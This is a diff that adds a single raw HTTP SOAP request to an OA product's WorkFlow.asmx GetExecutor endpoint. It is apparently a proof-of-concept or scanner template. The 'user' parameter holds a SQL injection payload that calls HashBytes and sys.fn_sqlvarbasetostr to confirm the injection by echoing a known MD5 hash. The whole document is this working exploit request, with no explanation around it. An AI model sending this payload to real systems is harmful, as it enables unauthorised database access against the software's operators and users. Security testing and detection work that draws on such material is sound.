@@ -1,0 +1,20 @@
+POST /oa/Common/WF/WorkFlow/WorkFlow.asmx HTTP/1.1
+Host: 
+Content-Type: text/xml
+Content-Length: 470
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Trident/7.0; rv 11.0) like Gecko
+Soapaction: "http://tempuri.org/GetExecutor"
+Accept-Encoding: gzip
+
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <GetExecutor xmlns="http://tempuri.org/">
+      <org>1</org>
+      <dept>1</dept>
+      <pos>1</pos>
+      <role>1</role>
+      <user>sys.fn_sqlvarbasetostr(HashBytes('MD5','vymsbmzs'))</user>
+    </GetExecutor>
+  </soap:Body>
+</soap:Envelope>
